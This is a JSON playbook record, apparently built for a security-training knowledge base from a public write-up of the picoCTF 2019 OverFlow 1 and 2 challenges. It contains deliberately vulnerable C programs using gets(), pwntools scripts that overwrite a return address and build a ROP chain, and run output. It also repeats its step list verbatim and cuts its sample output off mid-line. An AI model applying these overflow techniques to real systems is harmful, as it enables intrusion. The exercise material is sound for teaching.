@@ -1,0 +1,237 @@
+{
+  "id": "dvd848-ctfs-1c78515c0948",
+  "technique_id": "TECH-49F2277DBE38F447",
+  "name": "OverFlow 1",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF",
+  "difficulty": "",
+  "os": "linux",
+  "services": [
+    "ssh"
+  ],
+  "technologies": [
+    "Python"
+  ],
+  "description": "You beat the first overflow challenge. Now overflow the buffer and change the return address to the flag function in this program?",
+  "concept": "You beat the first overflow challenge. Now overflow the buffer and change the return address to the flag function in this program?",
+  "objective": "Reproduce the documented solution for OverFlow 1 and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Description:",
+    "Solution:"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "Dvd848/CTFs",
+    "url": "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/OverFlow_1.md",
+    "author": "Dvd848",
+    "license": "not stated",
+    "path": "2019_picoCTF/OverFlow_1.md",
+    "commit": "eaad41f2cb9679fd9be8ce6ab36018ec48008228",
+    "retrieved_at": "2026-11-26T13:54:37.600200+00:00",
+    "content_sha256": "07f4034591974fab320322a7843768ae70264b48a1eb41696e4c1f4a3b7751ee",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "external_writeups": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/OverFlow_2.md"
+    ],
+    "playbook_sha256": "bdafb60a81fe1ffe5eae47f48380d60192ee780717cdd251bae54104f994c80c",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 0,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 2,
+          "kind": "python",
+          "error": "python: SyntaxError: Missing parentheses in call to 'print'. Did you mean print(...)? (<step-2>, line 41)"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/OverFlow_1.md",
+      "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/OverFlow_2.md"
+    ],
+    "format": "markdown"
+  },
+  "source_urls": [
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/OverFlow_1.md",
+    "https://github.com/Dvd848/CTFs/blob/eaad41f2cb9679fd9be8ce6ab36018ec48008228/2019_picoCTF/OverFlow_2.md"
+  ],
+  "source_repository": "Dvd848/CTFs",
+  "author": "Dvd848",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 0/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:54:37.600251+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "OverFlow 1",
+      "buffer_overflow",
+      "picoCTF"
+    ],
+    "services": [
+      "ssh"
+    ],
+    "os": "linux"
+  },
+  "steps": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "You beat the first overflow challenge. Now overflow the buffer and change the return address to the flag function in this program?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n#include \"asm.h\"\n\n#define BUFFSIZE 64\n#define FLAGSIZE 64\n\nvoid flag() {\n  char buf[FLAGSIZE];\n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(buf,FLAGSIZE,f);\n  printf(buf);\n}\n\nvoid vuln(){\n  char buf[BUFFSIZE];\n  gets(buf);\n\n  printf(\"Woah, were jumping to 0x%x !\\n\", get_return_address());\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  puts(\"Give me a string and lets see what happens: \");\n  vuln();\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's buffer overflow 1. We override vuln's return address by writing 76 bytes of padding (found using the pwntools cyclic utility) and an extra 4 bytes containing the address we want to jump to: flag(). Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/overflow-1_1_e792baa0d29d24699530e6a26071a260/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    No canary found\n# NX:       NX disabled\n# PIE:      No PIE (0x8048000)\n# RWX:      Has RWX segments\nimport os\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Give me a string and lets see what happens: \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(100, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {}\".format(offset))\n    return offset\n\noverflow_offset = get_overflow_offset()\n\nio = start()\npayload = fit({overflow_offset: exe.symbols[\"flag\"]})\nlog.info(\"Sending payload: \\n{}\".format(hexdump(payload)))\n\nsend_payload(io, payload)\nprint io.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/OverFlow_1# python exploit.py\n[*] '/media/sf_CTFs/pico/OverFlow_1/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX disabled\n    PIE:      No PIE (0x8048000)\n    RWX:      Has RWX segments\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.zXCJmmb22s'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/overflow-1_1_e792baa0d29d24699530e6a26071a260'\n[+] Starting local process '/media/sf_CTFs/pico/OverFlow_1/vuln': pid 1204\n[*] Process '/media/sf_CTFs/pico/OverFlow_1/vuln' sto",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "description-2",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Now try overwriting arguments. Can you get the flag from this program?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 176\n#define FLAGSIZE 64\n\nvoid flag(unsigned int arg1, unsigned int arg2) {\n  char buf[FLAGSIZE];\n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(buf,FLAGSIZE,f);\n  if (arg1 != 0xDEADBEEF)\n    return;\n  if (arg2 != 0xC0DED00D)\n    return;\n  printf(buf);\n}\n\nvoid vuln(){\n  char buf[BUFSIZE];\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  puts(\"Please enter your string: \");\n  vuln();\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-2",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's buffer overflow 2. We just create a ROP chain using pwntools and feed it the appropriate parameters. Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/overflow-2_3_051820c27c2e8c060021c0b9705ae446/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    No canary found\n# NX:       NX enabled\n# PIE:      No PIE (0x8048000)\n\nimport os\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Please enter your string: \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(200, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {}\".format(offset))\n    return offset\n\noverflow_offset = get_overflow_offset()\n\nrop = ROP(context.binary)\nrop.flag(0xDEADBEEF, 0xC0DED00D)\n\nlog.info(\"ROP: \\n{}\".format(rop.dump()))\n\nio = start()\npayload = fit({overflow_offset: str(rop)}, filler = 'A')\nlog.info(\"Sending payload: \\n{}\".format(hexdump(payload)))\n\nsend_payload(io, payload)\nprint io.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/OverFlow_2# python exploit.py\n[*] '/media/sf_CTFs/pico/OverFlow_2/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.f8okibBswc'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/overflow-2_3_051820c27c2e8c060021c0b9705ae446'\n[+] Starting local process '/media/sf_CTFs/pico/OverFlow_2/vuln': pid 1058\n[*] Process '/media/sf_CTFs/pico/OverFlow_2/vuln' stopped with exit code -11 (SIGSEGV",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "description",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "You beat the first overflow challenge. Now overflow the buffer and change the return address to the flag function in this program?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n#include \"asm.h\"\n\n#define BUFFSIZE 64\n#define FLAGSIZE 64\n\nvoid flag() {\n  char buf[FLAGSIZE];\n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(buf,FLAGSIZE,f);\n  printf(buf);\n}\n\nvoid vuln(){\n  char buf[BUFFSIZE];\n  gets(buf);\n\n  printf(\"Woah, were jumping to 0x%x !\\n\", get_return_address());\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n  puts(\"Give me a string and lets see what happens: \");\n  vuln();\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's buffer overflow 1. We override vuln's return address by writing 76 bytes of padding (found using the pwntools cyclic utility) and an extra 4 bytes containing the address we want to jump to: flag(). Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/overflow-1_1_e792baa0d29d24699530e6a26071a260/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    No canary found\n# NX:       NX disabled\n# PIE:      No PIE (0x8048000)\n# RWX:      Has RWX segments\nimport os\n\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Give me a string and lets see what happens: \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(100, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {}\".format(offset))\n    return offset\n\noverflow_offset = get_overflow_offset()\n\nio = start()\npayload = fit({overflow_offset: exe.symbols[\"flag\"]})\nlog.info(\"Sending payload: \\n{}\".format(hexdump(payload)))\n\nsend_payload(io, payload)\nprint io.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/OverFlow_1# python exploit.py\n[*] '/media/sf_CTFs/pico/OverFlow_1/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX disabled\n    PIE:      No PIE (0x8048000)\n    RWX:      Has RWX segments\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.zXCJmmb22s'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/overflow-1_1_e792baa0d29d24699530e6a26071a260'\n[+] Starting local process '/media/sf_CTFs/pico/OverFlow_1/vuln': pid 1204\n[*] Process '/media/sf_CTFs/pico/OverFlow_1/vuln' sto",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "description-2",
+      "phase": "analysis",
+      "title": "Description:",
+      "action": "Now try overwriting arguments. Can you get the flag from this program?",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "#include \n#include \n#include \n#include \n#include \n\n#define BUFSIZE 176\n#define FLAGSIZE 64\n\nvoid flag(unsigned int arg1, unsigned int arg2) {\n  char buf[FLAGSIZE];\n  FILE *f = fopen(\"flag.txt\",\"r\");\n  if (f == NULL) {\n    printf(\"Flag File is Missing. Problem is Misconfigured, please contact an Admin if you are running this on the shell server.\\n\");\n    exit(0);\n  }\n\n  fgets(buf,FLAGSIZE,f);\n  if (arg1 != 0xDEADBEEF)\n    return;\n  if (arg2 != 0xC0DED00D)\n    return;\n  printf(buf);\n}\n\nvoid vuln(){\n  char buf[BUFSIZE];\n  gets(buf);\n  puts(buf);\n}\n\nint main(int argc, char **argv){\n\n  setvbuf(stdout, NULL, _IONBF, 0);\n  \n  gid_t gid = getegid();\n  setresgid(gid, gid, gid);\n\n  puts(\"Please enter your string: \");\n  vuln();\n  return 0;\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "",
+      "next_step": "Solution:",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "solution-2",
+      "phase": "exploitation",
+      "title": "Solution:",
+      "action": "This challenge is similar to last year's buffer overflow 2. We just create a ROP chain using pwntools and feed it the appropriate parameters. Output:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "# First, generate a pwntools template using:\n# pwn template --host 2019shell1.picoctf.com --user dvdalt --path /problems/overflow-2_3_051820c27c2e8c060021c0b9705ae446/vuln\n\n#===========================================================\n#                    EXPLOIT GOES HERE\n#===========================================================\n# Arch:     i386-32-little\n# RELRO:    Partial RELRO\n# Stack:    No canary found\n# NX:       NX enabled\n# PIE:      No PIE (0x8048000)\n\nimport os\nif shell is not None:\n    shell.set_working_directory(os.path.dirname(remote_path))\n\ndef send_payload(proc, payload):\n    proc.sendlineafter(\"Please enter your string: \", payload)\n\ndef get_overflow_offset():\n    # It's problematic to create a core dump on an NTFS file system,\n    # so reconfigure core dumps to be created elsewhere\n    os.system(\"echo ~/core/core_dump > /proc/sys/kernel/core_pattern\")\n    os.system(\"rm core.* > /dev/null\")\n    proc = process(exe.path)\n    payload = cyclic(200, n = exe.bytes)\n    send_payload(proc, payload)\n    proc.wait()\n    offset = cyclic_find(proc.corefile.fault_addr, n = exe.bytes )\n    log.info(\"Overflow offset: {}\".format(offset))\n    return offset\n\noverflow_offset = get_overflow_offset()\n\nrop = ROP(context.binary)\nrop.flag(0xDEADBEEF, 0xC0DED00D)\n\nlog.info(\"ROP: \\n{}\".format(rop.dump()))\n\nio = start()\npayload = fit({overflow_offset: str(rop)}, filler = 'A')\nlog.info(\"Sending payload: \\n{}\".format(hexdump(payload)))\n\nsend_payload(io, payload)\nprint io.recvall()",
+      "language": "python",
+      "tool": "",
+      "expected": "root@kali:/media/sf_CTFs/pico/OverFlow_2# python exploit.py\n[*] '/media/sf_CTFs/pico/OverFlow_2/vuln'\n    Arch:     i386-32-little\n    RELRO:    Partial RELRO\n    Stack:    No canary found\n    NX:       NX enabled\n    PIE:      No PIE (0x8048000)\n[+] Connecting to 2019shell1.picoctf.com on port 22: Done\n[*] dvdalt@2019shell1.picoctf.com:\n    Distro    Ubuntu 18.04\n    OS:       linux\n    Arch:     amd64\n    Version:  4.15.0\n    ASLR:     Enabled\n[+] Opening new channel: 'pwd': Done\n[+] Receiving all data: Done (13B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/tmp/tmp.f8okibBswc'\n[+] Opening new channel: 'ln -s /home/dvdalt/* .': Done\n[+] Receiving all data: Done (0B)\n[*] Closed SSH channel with 2019shell1.picoctf.com\n[*] Working directory: '/problems/overflow-2_3_051820c27c2e8c060021c0b9705ae446'\n[+] Starting local process '/media/sf_CTFs/pico/OverFlow_2/vuln': pid 1058\n[*] Process '/media/sf_CTFs/pico/OverFlow_2/vuln' stopped with exit code -11 (SIGSEGV",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:54:37.995073+00:00",
+  "updated_at": "2026-11-26T14:20:12.852381+00:00"
+}
